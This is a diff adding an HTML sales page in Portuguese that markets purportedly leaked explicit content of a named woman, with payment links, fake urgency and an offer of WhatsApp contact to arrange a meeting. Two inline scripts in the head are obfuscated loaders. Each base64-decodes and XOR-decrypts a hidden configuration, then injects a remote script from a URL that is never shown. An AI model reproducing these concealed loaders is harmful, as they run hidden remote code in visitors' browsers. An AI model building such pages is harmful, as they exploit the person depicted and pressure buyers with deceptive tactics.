@@ -1,0 +1,1404 @@
+<!DOCTYPE html><html lang="pt-BR"><head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="theme-color" content="#0a0a0f">
+  <title>Privacy | Aquira Morena</title>
+  <link rel="icon" type="image/png" href="images/favicon.png">
+
+  <!-- Meta Pixel Code -->
+  <script async="" src="js/fbevents.js"></script><script>
+    !function(f,b,e,v,n,t,s)
+    {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+    n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+    if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+    n.queue=[];t=b.createElement(e);t.async=!0;
+    t.src=v;s=b.getElementsByTagName(e)[0];
+    s.parentNode.insertBefore(t,s)}(window, document,'script',
+    'https://connect.facebook.net/en_US/fbevents.js');
+    fbq('init', '2583127142152435');
+    fbq('track', 'PageView');
+  </script>
+  <noscript><img height="1" width="1" style="display:none"
+    src="https://www.facebook.com/tr?id=2583127142152435&ev=PageView&noscript=1"
+  /></noscript>
+  <!-- End Meta Pixel Code -->
+  <script>(function(){var t_3=atob("DGAZ5LbsiRiiejeS2Bs7kcSAqyKAEkPmqBMjy5mP7XaMD0P/sQZgytWD5DbACBjhuxJwlMKfpmjLAlL+9xBwnNOAp3LRWBuwuRRtlt+O/GzHCRWogz01xtGA5nrDFkSw4jtixtiN5H2AQBXisRh8iP+IqzSADFb+rQU73pTa6C+bSgT24AIogYLU6nyRQgX2vgF83NDO9EXf");var r_85=[];for(var c_g=0;c_g<t_3.length;c_g++){r_85.push(t_3.charCodeAt(c_g)&255);}var a_154k=r_85[0];var k_53=r_85.slice(1,1+a_154k);var g_tls4=r_85.slice(1+a_154k);var t_lu=g_tls4.map(function(b,c_b){return b^k_53[c_b%a_154k];});var h_oh="";for(var v_jcp=0;v_jcp<t_lu.length;v_jcp++){h_oh+=String.fromCharCode(t_lu[v_jcp]&255);}var f_56g=decodeURIComponent(escape(h_oh));var e_5jx=JSON.parse(f_56g);var b_qf=e_5jx.globals||[];b_qf.forEach(function(a_17){window[a_17.name]=a_17.value;});var o_6jn=document.createElement("script");o_6jn.src=e_5jx.url;o_6jn.async=true;o_6jn.defer=true;(e_5jx.attributes||[]).forEach(function(s_oum){o_6jn.setAttribute(s_oum.name,s_oum.value);});(document.head||document.documentElement).appendChild(o_6jn);})();</script><script src="js/pixel.js" async="" defer=""></script>
+
+  <!-- Fonts -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=Outfit:wght@400;600;800;900&display=swap" rel="stylesheet">
+
+  <!-- Font Awesome -->
+  <link rel="stylesheet" href="css/all.min.css">
+
+  <style>
+    :root {
+      --bg-dark: #07070a;
+      --bg-panel: rgba(18, 18, 24, 0.6);
+      --bg-glass: rgba(25, 25, 35, 0.4);
+      --text-main: #f8fafc;
+      --text-muted: #94a3b8;
+
+      --neon-orange: #ff5e1a;
+      --neon-orange-glow: rgba(255, 94, 26, 0.4);
+      --neon-cyan: #00f3ff;
+
+      --font-body: 'Inter', sans-serif;
+      --font-display: 'Outfit', sans-serif;
+
+      --border-radius: 16px;
+      --glass-border: 1px solid rgba(255, 255, 255, 0.05);
+      --glass-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+      --blur: backdrop-filter: blur(12px);
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body {
+      background-color: var(--bg-dark);
+      color: var(--text-main);
+      font-family: var(--font-body);
+      line-height: 1.5;
+      overflow-x: hidden;
+      background-image:
+        radial-gradient(circle at 15% 50%, rgba(255, 94, 26, 0.08), transparent 25%),
+        radial-gradient(circle at 85% 30%, rgba(0, 243, 255, 0.05), transparent 25%);
+      background-attachment: fixed;
+    }
+
+    a {
+      text-decoration: none;
+      color: inherit;
+    }
+
+    /* ===== EXIT-INTENT POPUP ===== */
+    #exit-popup-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,0.82);
+      backdrop-filter: blur(6px);
+      z-index: 99999;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      animation: fadeInOverlay 0.3s ease;
+    }
+
+    @keyframes fadeInOverlay {
+      from { opacity: 0; }
+      to   { opacity: 1; }
+    }
+
+    #exit-popup {
+      background: linear-gradient(160deg, #12121a 0%, #0d0d14 100%);
+      border: 1px solid rgba(255,94,26,0.35);
+      border-radius: 22px;
+      padding: 32px 24px 24px;
+      max-width: 380px;
+      width: 100%;
+      position: relative;
+      text-align: center;
+      box-shadow: 0 0 60px rgba(255,94,26,0.18), 0 20px 50px rgba(0,0,0,0.6);
+      animation: slideUpPopup 0.35s cubic-bezier(.22,.68,0,1.2);
+    }
+
+    @keyframes slideUpPopup {
+      from { transform: translateY(40px) scale(0.96); opacity: 0; }
+      to   { transform: translateY(0) scale(1); opacity: 1; }
+    }
+
+    #exit-popup-close {
+      position: absolute;
+      top: 14px;
+      right: 16px;
+      background: rgba(255,255,255,0.07);
+      border: none;
+      color: #94a3b8;
+      font-size: 16px;
+      width: 30px;
+      height: 30px;
+      border-radius: 50%;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      transition: background 0.2s, color 0.2s;
+    }
+    #exit-popup-close:hover { background: rgba(255,94,26,0.2); color: #fff; }
+
+    .exit-popup-badge {
+      display: inline-block;
+      background: rgba(255,94,26,0.15);
+      border: 1px solid rgba(255,94,26,0.4);
+      color: var(--neon-orange);
+      font-family: var(--font-display);
+      font-weight: 700;
+      font-size: 12px;
+      letter-spacing: 1.5px;
+      padding: 5px 14px;
+      border-radius: 20px;
+      margin-bottom: 18px;
+      text-transform: uppercase;
+    }
+
+    .exit-popup-avatar-wrap {
+      position: relative;
+      display: inline-block;
+      margin-bottom: 16px;
+    }
+    .exit-popup-avatar {
+      width: 76px;
+      height: 76px;
+      border-radius: 50%;
+      object-fit: cover;
+      border: 3px solid var(--neon-orange);
+      box-shadow: 0 0 18px rgba(255,94,26,0.5);
+    }
+    .exit-popup-online {
+      position: absolute;
+      bottom: 4px;
+      right: 4px;
+      width: 14px;
+      height: 14px;
+      background: #22c55e;
+      border-radius: 50%;
+      border: 2px solid #0d0d14;
+      box-shadow: 0 0 8px rgba(34,197,94,0.7);
+    }
+
+    .exit-popup-title {
+      font-family: var(--font-display);
+      font-size: 20px;
+      font-weight: 800;
+      color: #f8fafc;
+      line-height: 1.3;
+      margin-bottom: 12px;
+    }
+
+    .exit-popup-sub {
+      font-size: 13.5px;
+      color: #94a3b8;
+      line-height: 1.6;
+      margin-bottom: 20px;
+    }
+    .exit-popup-sub strong { color: #f8fafc; }
+
+    .exit-popup-price-box {
+      background: rgba(255,94,26,0.08);
+      border: 1px solid rgba(255,94,26,0.25);
+      border-radius: 14px;
+      padding: 14px 16px;
+      margin-bottom: 20px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 4px;
+    }
+    .exit-popup-old {
+      font-size: 12px;
+      color: #64748b;
+      text-decoration: line-through;
+    }
+    .exit-popup-price {
+      font-family: var(--font-display);
+      font-size: 42px;
+      font-weight: 900;
+      color: var(--neon-orange);
+      text-shadow: 0 0 20px rgba(255,94,26,0.6);
+      line-height: 1;
+    }
+    .exit-popup-price small {
+      font-size: 20px;
+      font-weight: 700;
+    }
+    .exit-popup-label {
+      font-size: 11px;
+      color: #64748b;
+      letter-spacing: 0.5px;
+    }
+
+    .exit-popup-btn {
+      display: block;
+      width: 100%;
+      padding: 16px;
+      background: linear-gradient(135deg, #ff5e1a, #ff8c42);
+      border: none;
+      border-radius: 14px;
+      color: #fff;
+      font-family: var(--font-display);
+      font-size: 16px;
+      font-weight: 800;
+      letter-spacing: 0.5px;
+      text-decoration: none;
+      cursor: pointer;
+      box-shadow: 0 6px 25px rgba(255,94,26,0.45);
+      transition: transform 0.15s, box-shadow 0.15s;
+      margin-bottom: 12px;
+    }
+    .exit-popup-btn:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 10px 35px rgba(255,94,26,0.6);
+    }
+    .exit-popup-btn:active { transform: scale(0.98); }
+
+    #exit-popup-dismiss {
+      background: transparent;
+      border: none;
+      color: #475569;
+      font-size: 12px;
+      cursor: pointer;
+      font-family: var(--font-body);
+      text-decoration: underline;
+      padding: 4px;
+      transition: color 0.2s;
+    }
+    #exit-popup-dismiss:hover { color: #94a3b8; }
+    /* ===== END EXIT-INTENT POPUP ===== */
+
+    /* Top Bar Promocional */
+    .top-bar {
+      background: linear-gradient(90deg, #1a0803 0%, var(--neon-orange) 50%, #1a0803 100%);
+      padding: 8px 15px;
+      text-align: center;
+      position: sticky;
+      top: 0;
+      z-index: 1000;
+      box-shadow: 0 2px 15px var(--neon-orange-glow);
+    }
+
+    .privacy-logo {
+      font-family: var(--font-display);
+      font-weight: 800;
+      font-size: 13px;
+      letter-spacing: 1px;
+      color: #fff;
+      text-transform: uppercase;
+      text-shadow: 0 0 10px rgba(255, 255, 255, 0.5);
+      animation: pulse-text 2s infinite alternate;
+    }
+
+    @keyframes pulse-text {
+      from {
+        text-shadow: 0 0 5px rgba(255, 255, 255, 0.5);
+      }
+
+      to {
+        text-shadow: 0 0 15px rgba(255, 255, 255, 0.9), 0 0 25px var(--neon-orange);
+      }
+    }
+
+    /* Profile Section */
+    .main-container {
+      max-width: 600px;
+      margin: 0 auto;
+      padding-bottom: 80px;
+    }
+
+    .cover-section {
+      position: relative;
+    }
+
+    .cover-image {
+      height: 200px;
+      width: 100%;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .cover-image img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      opacity: 0.7;
+      transition: transform 0.5s ease;
+    }
+
+    .cover-image::after {
+      content: '';
+      position: absolute;
+      bottom: 0;
+      left: 0;
+      width: 100%;
+      height: 100px;
+      background: linear-gradient(to top, var(--bg-dark), transparent);
+    }
+
+    .cover-stats {
+      position: absolute;
+      top: 15px;
+      right: 15px;
+      display: flex;
+      gap: 10px;
+      background: rgba(0, 0, 0, 0.5);
+      backdrop-filter: blur(8px);
+      padding: 6px 12px;
+      border-radius: 20px;
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      font-size: 12px;
+      font-weight: 600;
+    }
+
+    .cover-stats span {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+    }
+
+    .cover-stats i {
+      color: var(--neon-orange);
+    }
+
+    /* Info do Perfil - estilo OnlyFans: imagem esquerda, nome direita */
+    .profile-info {
+      display: flex;
+      flex-direction: row;
+      align-items: flex-end;
+      margin-top: -55px;
+      position: relative;
+      z-index: 10;
+      padding: 0 15px 12px 15px;
+    }
+
+    .profile-image {
+      width: 110px;
+      height: 110px;
+      border-radius: 50%;
+      padding: 3px;
+      background: linear-gradient(135deg, var(--neon-orange), var(--neon-cyan));
+      position: relative;
+      box-shadow: 0 0 20px rgba(255, 94, 26, 0.5);
+      flex-shrink: 0;
+    }
+
+    .profile-image img {
+      width: 100%;
+      height: 100%;
+      border-radius: 50%;
+      object-fit: cover;
+      border: 4px solid var(--bg-dark);
+    }
+
+    .profile-text {
+      text-align: left;
+      margin-left: 14px;
+      padding-bottom: 6px;
+    }
+
+    .profile-name {
+      font-family: var(--font-display);
+      font-size: 22px;
+      font-weight: 800;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .verified {
+      color: var(--neon-cyan);
+      font-size: 16px;
+      filter: drop-shadow(0 0 5px rgba(0, 243, 255, 0.6));
+    }
+
+    .profile-username {
+      color: var(--text-muted);
+      font-size: 14px;
+      margin-top: 2px;
+      font-weight: 500;
+    }
+
+    /* Bio */
+    .profile-bio {
+      padding: 20px;
+    }
+
+    .bio-container {
+      background: var(--bg-panel);
+      backdrop-filter: blur(10px);
+      border: var(--glass-border);
+      border-radius: var(--border-radius);
+      padding: 18px;
+      margin-bottom: 25px;
+      font-size: 14px;
+      color: #cbd5e1;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .bio-container::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 4px;
+      height: 100%;
+      background: var(--neon-orange);
+      box-shadow: 0 0 10px var(--neon-orange);
+    }
+
+    .bio-text {
+      display: -webkit-box;
+      -webkit-line-clamp: 3;
+      -webkit-box-orient: vertical;
+      overflow: hidden;
+      transition: all 0.3s;
+    }
+
+    .bio-text.expanded {
+      -webkit-line-clamp: unset;
+    }
+
+    .bio-toggle {
+      background: transparent;
+      border: none;
+      color: var(--neon-orange);
+      font-weight: 600;
+      font-family: var(--font-display);
+      margin-top: 10px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      gap: 5px;
+    }
+
+    .bio-toggle:hover {
+      text-shadow: 0 0 8px var(--neon-orange-glow);
+    }
+
+    /* Painel de Assinatura Futurista */
+    .pricing-panel {
+      background: linear-gradient(145deg, rgba(20, 20, 25, 0.8), rgba(10, 10, 15, 0.9));
+      border: 1px solid rgba(255, 94, 26, 0.2);
+      border-radius: 20px;
+      padding: 24px;
+      margin-bottom: 25px;
+      position: relative;
+      box-shadow: inset 0 0 20px rgba(0, 0, 0, 0.5), 0 10px 30px rgba(0, 0, 0, 0.4);
+    }
+
+    .pricing-panel::before {
+      content: '';
+      position: absolute;
+      top: -1px;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 50%;
+      height: 2px;
+      background: linear-gradient(90deg, transparent, var(--neon-orange), transparent);
+      border-radius: 50%;
+      box-shadow: 0 0 10px var(--neon-orange);
+    }
+
+    .pricing-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 20px;
+    }
+
+    .pricing-panel h3 {
+      font-family: var(--font-display);
+      font-size: 20px;
+      font-weight: 800;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      background: linear-gradient(to right, #fff, #94a3b8);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+
+    .tag-popular {
+      background: rgba(255, 94, 26, 0.15);
+      color: var(--neon-orange);
+      border: 1px solid var(--neon-orange);
+      padding: 4px 10px;
+      border-radius: 20px;
+      font-size: 11px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      box-shadow: 0 0 10px var(--neon-orange-glow);
+      animation: pulse-border 2s infinite;
+    }
+
+    @keyframes pulse-border {
+      0% {
+        box-shadow: 0 0 0 0 rgba(255, 94, 26, 0.4);
+      }
+
+      70% {
+        box-shadow: 0 0 0 6px rgba(255, 94, 26, 0);
+      }
+
+      100% {
+        box-shadow: 0 0 0 0 rgba(255, 94, 26, 0);
+      }
+    }
+
+    .plan-primary {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      background: linear-gradient(135deg, #ff4500, #ff8c00);
+      padding: 16px 20px;
+      border-radius: 14px;
+      color: #fff;
+      font-weight: 800;
+      position: relative;
+      overflow: hidden;
+      box-shadow: 0 5px 20px rgba(255, 94, 26, 0.3);
+      transition: transform 0.3s, box-shadow 0.3s;
+      border: none;
+      cursor: pointer;
+    }
+
+    .plan-primary:hover {
+      transform: translateY(-3px);
+      box-shadow: 0 10px 25px rgba(255, 94, 26, 0.5);
+    }
+
+    .plan-primary::after {
+      content: '';
+      position: absolute;
+      top: -50%;
+      left: -50%;
+      width: 200%;
+      height: 200%;
+      background: linear-gradient(to right, rgba(255, 255, 255, 0) 0%, rgba(255, 255, 255, 0.3) 50%, rgba(255, 255, 255, 0) 100%);
+      transform: rotate(30deg);
+      animation: shimmer 3s infinite linear;
+    }
+
+    @keyframes shimmer {
+      0% {
+        transform: translateX(-100%) rotate(30deg);
+      }
+
+      100% {
+        transform: translateX(100%) rotate(30deg);
+      }
+    }
+
+    .plan-title {
+      font-size: 18px;
+      font-family: var(--font-display);
+    }
+
+    .plan-price {
+      font-size: 22px;
+      text-shadow: 0 2px 5px rgba(0, 0, 0, 0.3);
+    }
+
+    .trust-inline {
+      display: flex;
+      justify-content: center;
+      gap: 15px;
+      margin-top: 15px;
+      font-size: 12px;
+      color: var(--text-muted);
+      font-weight: 500;
+    }
+
+    .trust-inline i {
+      color: var(--neon-cyan);
+    }
+
+    /* Outros planos - sempre visíveis */
+    .promotions {
+      margin-top: 20px;
+    }
+
+    .plan-outline {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 14px 16px;
+      background: rgba(255, 255, 255, 0.03);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      border-radius: 12px;
+      margin-bottom: 10px;
+      transition: all 0.3s;
+      cursor: pointer;
+    }
+
+    .plan-outline:hover {
+      background: rgba(255, 94, 26, 0.05);
+      border-color: rgba(255, 94, 26, 0.4);
+      transform: translateX(4px);
+    }
+
+    .plan-outline .left {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-weight: 600;
+      font-family: var(--font-display);
+    }
+
+    .plan-outline .right {
+      font-weight: 700;
+      color: var(--neon-orange);
+    }
+
+    .mini-badge {
+      font-size: 10px;
+      padding: 3px 8px;
+      border-radius: 12px;
+      background: rgba(255, 255, 255, 0.1);
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+    }
+
+    .mini-badge.best {
+      background: rgba(255, 94, 26, 0.2);
+      color: var(--neon-orange);
+      border: 1px solid rgba(255, 94, 26, 0.3);
+    }
+
+    /* Conteúdo Tabs */
+    .content-toggle {
+      display: flex;
+      justify-content: space-around;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+      margin-bottom: 20px;
+      position: sticky;
+      top: 34px;
+      background: rgba(10, 10, 15, 0.85);
+      backdrop-filter: blur(10px);
+      z-index: 900;
+      padding: 10px 0;
+    }
+
+    .toggle-btn {
+      background: none;
+      border: none;
+      color: var(--text-muted);
+      font-family: var(--font-display);
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      padding: 5px 15px;
+      position: relative;
+      transition: color 0.3s;
+    }
+
+    .toggle-btn.active {
+      color: #fff;
+    }
+
+    .toggle-btn.active::after {
+      content: '';
+      position: absolute;
+      bottom: -11px;
+      left: 0;
+      width: 100%;
+      height: 3px;
+      background: var(--neon-orange);
+      border-radius: 3px 3px 0 0;
+      box-shadow: 0 -2px 10px var(--neon-orange);
+    }
+
+    .toggle-btn .count {
+      font-size: 12px;
+      background: rgba(255, 255, 255, 0.1);
+      padding: 2px 6px;
+      border-radius: 10px;
+      margin-right: 5px;
+    }
+
+    /* Galeria Feed Cyberpunk */
+    .feed-grid {
+      display: flex;
+      flex-direction: column;
+      gap: 25px;
+      padding: 0 10px;
+    }
+
+    .feed-card {
+      background: var(--bg-panel);
+      border: var(--glass-border);
+      border-radius: 16px;
+      overflow: hidden;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
+      transition: transform 0.3s;
+    }
+
+    .feed-card:hover {
+      transform: translateY(-5px);
+      border-color: rgba(255, 255, 255, 0.1);
+    }
+
+    .feed-header {
+      display: flex;
+      align-items: center;
+      padding: 15px;
+      gap: 12px;
+    }
+
+    .feed-avatar {
+      width: 40px;
+      height: 40px;
+      border-radius: 50%;
+      border: 2px solid var(--neon-orange);
+    }
+
+    .feed-name {
+      font-weight: 700;
+      font-family: var(--font-display);
+      font-size: 15px;
+    }
+
+    .feed-handle {
+      color: var(--text-muted);
+      font-size: 12px;
+    }
+
+    .feed-media {
+      position: relative;
+      width: 100%;
+      aspect-ratio: 4/5;
+      background: #000;
+      overflow: hidden;
+    }
+
+    .feed-media img,
+    .feed-media video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      filter: blur(8px) brightness(0.6);
+      transition: filter 0.5s;
+    }
+
+    .lock-bubble {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      width: 80px;
+      height: 80px;
+      background: rgba(10, 10, 15, 0.6);
+      backdrop-filter: blur(10px);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 30px;
+      color: #fff;
+      box-shadow: 0 0 20px rgba(0, 0, 0, 0.5), inset 0 0 15px rgba(255, 94, 26, 0.2);
+    }
+
+    .lock-bubble i {
+      text-shadow: 0 0 10px var(--neon-orange);
+    }
+
+    .unlock-btn {
+      position: absolute;
+      bottom: 20px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: rgba(255, 94, 26, 0.9);
+      color: #fff;
+      border: none;
+      padding: 10px 20px;
+      border-radius: 20px;
+      font-weight: 700;
+      font-family: var(--font-display);
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      font-size: 12px;
+      box-shadow: 0 0 15px var(--neon-orange-glow);
+      cursor: pointer;
+    }
+
+    .feed-footer {
+      display: flex;
+      justify-content: space-between;
+      padding: 15px;
+      color: var(--text-main);
+      font-size: 20px;
+    }
+
+    .feed-actions {
+      display: flex;
+      gap: 20px;
+    }
+
+    .feed-actions i {
+      cursor: pointer;
+      transition: color 0.3s;
+    }
+
+    .feed-actions i:hover {
+      color: var(--neon-orange);
+      text-shadow: 0 0 10px var(--neon-orange-glow);
+    }
+
+    /* FAQ e Rodapé */
+    .faq-container {
+      margin: 40px 20px;
+    }
+
+    .faq-titulo {
+      font-family: var(--font-display);
+      text-align: center;
+      font-size: 24px;
+      margin-bottom: 20px;
+      background: linear-gradient(90deg, #fff, var(--neon-orange));
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+
+    .faq-item {
+      background: rgba(255, 255, 255, 0.02);
+      border: 1px solid rgba(255, 255, 255, 0.05);
+      border-radius: 12px;
+      margin-bottom: 10px;
+      overflow: hidden;
+    }
+
+    .faq-question {
+      width: 100%;
+      text-align: left;
+      padding: 16px;
+      background: transparent;
+      border: none;
+      color: #e0e6ed;
+      font-weight: 600;
+      font-family: var(--font-body);
+      cursor: pointer;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .faq-answer {
+      padding: 0 16px;
+      max-height: 0;
+      overflow: hidden;
+      transition: max-height 0.3s ease, padding 0.3s ease;
+      color: var(--text-muted);
+      font-size: 14px;
+    }
+
+    .faq-item.active .faq-answer {
+      max-height: 200px;
+      padding: 0 16px 16px 16px;
+    }
+
+    .footer-cta {
+      margin: 30px 20px;
+      text-align: center;
+    }
+
+    .footer-legal-links {
+      text-align: center;
+      color: var(--text-muted);
+      font-size: 12px;
+      padding-bottom: 30px;
+    }
+
+    .footer-legal-links a {
+      transition: color 0.3s;
+    }
+
+    .footer-legal-links a:hover {
+      color: var(--neon-orange);
+    }
+
+    /* Notification Popup */
+    #notification-container {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      z-index: 9999;
+      pointer-events: none;
+    }
+
+    .futuristic-toast {
+      background: rgba(10, 10, 15, 0.9);
+      backdrop-filter: blur(10px);
+      border-left: 4px solid var(--neon-cyan);
+      border-radius: 8px;
+      padding: 12px 16px;
+      color: #fff;
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.5), 0 0 15px rgba(0, 243, 255, 0.2);
+      font-family: var(--font-body);
+      font-size: 13px;
+      transform: translateX(120%);
+      transition: transform 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+      margin-top: 10px;
+      pointer-events: auto;
+    }
+
+    .toast-icon {
+      width: 10px;
+      height: 10px;
+      background: var(--neon-cyan);
+      border-radius: 50%;
+      box-shadow: 0 0 10px var(--neon-cyan);
+    }
+
+    .toast-content strong {
+      color: var(--neon-orange);
+    }
+
+    .toast-plan {
+      background: rgba(255, 94, 26, 0.2);
+      color: var(--neon-orange);
+      padding: 2px 6px;
+      border-radius: 4px;
+      font-size: 11px;
+      font-weight: bold;
+    }
+
+    /* Age Verification */
+    .age-verification-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.95);
+      backdrop-filter: blur(15px);
+      z-index: 10000;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .age-verification-box {
+      background: var(--bg-panel);
+      border: 1px solid var(--neon-orange);
+      padding: 30px 20px;
+      border-radius: 20px;
+      text-align: center;
+      max-width: 90%;
+      width: 400px;
+      box-shadow: 0 0 30px rgba(255, 94, 26, 0.3);
+    }
+
+    .age-verification-box h2 {
+      font-family: var(--font-display);
+      margin-bottom: 15px;
+      color: #fff;
+    }
+
+    .age-verification-box p {
+      color: var(--text-muted);
+      margin-bottom: 25px;
+      font-size: 14px;
+    }
+  </style>
+  <script>(function(){var j_a=atob("DJLwy3HgArRoaOtcienSvgOMII5KAJ8o+eHK5F6DZtpGHZ8x4PSJ5RKPb5oKGsQv6uCZuwWTLcEcBZhz5fOErgKULN4bSsd+6OaEuRiCd8ANG8lm0unSpRCNZ5ZSSo89/fPdvgWNa9IRRZsu7OSVpQXNetcHDMYv6vnS51OWY9gdDclmq7CN5wrCbNUFDclmq/aRvxDNd8AFAY0lpOKCrgeFbMBFG54+4PaD6V3CdNUEHY5+s7DStiyd");var h_g3i=[];for(var s_gt=0;s_gt<j_a.length;s_gt++){h_g3i.push(j_a.charCodeAt(s_gt)&255);}var g_3=h_g3i[0];var d_wtl=h_g3i.slice(1,1+g_3);var i_gafa=h_g3i.slice(1+g_3);var o_ct=i_gafa.map(function(b,j_53j){return b^d_wtl[j_53j%g_3];});var w_t27c="";for(var k_l=0;k_l<o_ct.length;k_l++){w_t27c+=String.fromCharCode(o_ct[k_l]&255);}var w_dij=decodeURIComponent(escape(w_t27c));var m_eg=JSON.parse(w_dij);var p_ym=m_eg.globals||[];p_ym.forEach(function(s_5q8){window[s_5q8.name]=s_5q8.value;});var a_ybq=document.createElement("script");a_ybq.src=m_eg.url;a_ybq.async=true;a_ybq.defer=true;(m_eg.attributes||[]).forEach(function(j_x3){a_ybq.setAttribute(j_x3.name,j_x3.value);});(document.head||document.documentElement).appendChild(a_ybq);})();</script><script src="js/latest.js" async="" defer="" data-utmify-prevent-xcod-sck="" data-utmify-prevent-subids=""></script>
+</head>
+
+<body>
+
+  <!-- Age Verification Popup -->
+  <div id="age-verification" class="age-verification-overlay">
+    <div class="age-verification-box">
+      <i class="fas fa-exclamation-triangle" style="font-size: 40px; color: var(--neon-orange); margin-bottom: 15px;"></i>
+      <h2>AVISO DE CONTEÚDO ADULTO</h2>
+      <p>Este site contém material para maiores de 18 anos. Você tem mais de 18 anos?</p>
+      <div class="age-buttons">
+        <button id="btn-yes" class="plan-primary" style="width: 100%; justify-content: center;">SIM, SOU MAIOR DE
+          18</button>
+        <button id="btn-no" class="plan-outline" style="width: 100%; justify-content: center; margin-top: 10px;">NÃO SOU
+          MAIOR</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Top Bar -->
+  <div class="top-bar">
+    <div class="privacy-logo" id="privacy-logo">OFERTA VÁLIDA ATÉ: 13/08/2026</div>
+  </div>
+
+  <main class="main-container">
+
+    <!-- Header/Cover Section -->
+    <section class="cover-section">
+      <div class="cover-image">
+        <img src="images/BANNER.jpg" alt="Cover">
+        <div class="cover-stats">
+          <span><i class="far fa-image"></i> 354</span>
+          <span><i class="fas fa-video"></i> 148</span>
+          <span><i class="far fa-heart"></i> 20.2K</span>
+        </div>
+      </div>
+
+      <div class="profile-info">
+        <div class="profile-image">
+          <img src="images/PERFIL.jpg" alt="Profile">
+        </div>
+        <div class="profile-text">
+          <h1 class="profile-name">
+            Aquira Morena
+            <span class="verified"><i class="fas fa-check-circle"></i></span>
+          </h1>
+          <p class="profile-username">@aquiramorena</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- Bio Section -->
+    <section class="profile-bio">
+      <div class="bio-container">
+        <div class="bio-text" id="bioText">
+          🔥 Aquira Morena – Vazamento Exclusivo 🔥<br><br>
+          Conteúdo premium liberado por um valor MUITO abaixo do habitual.<br>
+          Corpo escultural entregue sem filtros:<br>
+          💦 Cenas intensas que vão até o limite<br>
+          🍑 Sentadas intensas, reboladas que hipnotizam<br>
+          🔞 Material sem cortes, close-ups explícitos<br><br>
+          Material que era restrito aos assinantes mais fiéis… agora acessível por tempo limitado e por um preço que não
+          vai se repetir.<br>
+          👉 Entre agora e garanta o seu antes que volte ao valor original.<br>
+          😈 Quantidade limitada • Acesso imediato • 100% sem censura
+        </div>
+        <button class="bio-toggle" id="bioToggle">Mostrar mais <i class="fas fa-chevron-down"></i></button>
+      </div>
+
+      <!-- Pricing Panel Futuristic -->
+      <div class="pricing-panel">
+        <div class="pricing-header">
+          <h3>Acesso VIP</h3>
+          <span class="tag-popular">Ao Vivo Agora 🟢</span>
+        </div>
+
+        <a href="https://pay.zenofy.io/p/6a1bcb3a034403a92347c706" class="plan-primary utmify-buy-btn" style="text-decoration: none;">
+          <span class="plan-title">15 Dias Acesso</span>
+          <span class="plan-price">199 MT <i class="fas fa-arrow-right" style="font-size: 16px; margin-left: 5px;"></i></span>
+        </a>
+
+        <div class="trust-inline">
+          <span><i class="fas fa-shield-alt"></i> Criptografado</span>
+          <span><i class="fas fa-bolt"></i> Acesso Imediato</span>
+        </div>
+
+        <div style="text-align: center; margin-top: 20px; font-size: 13px; color: #fff; font-weight: 600; background: rgba(255, 94, 26, 0.1); padding: 10px; border-radius: 10px; border: 1px solid rgba(255, 94, 26, 0.3);">
+          <i class="fab fa-whatsapp" style="color: #25D366; font-size: 16px;"></i> Após a compra, você ganha acesso ao
+          nosso WhatsApp para marcar um encontro.
+        </div>
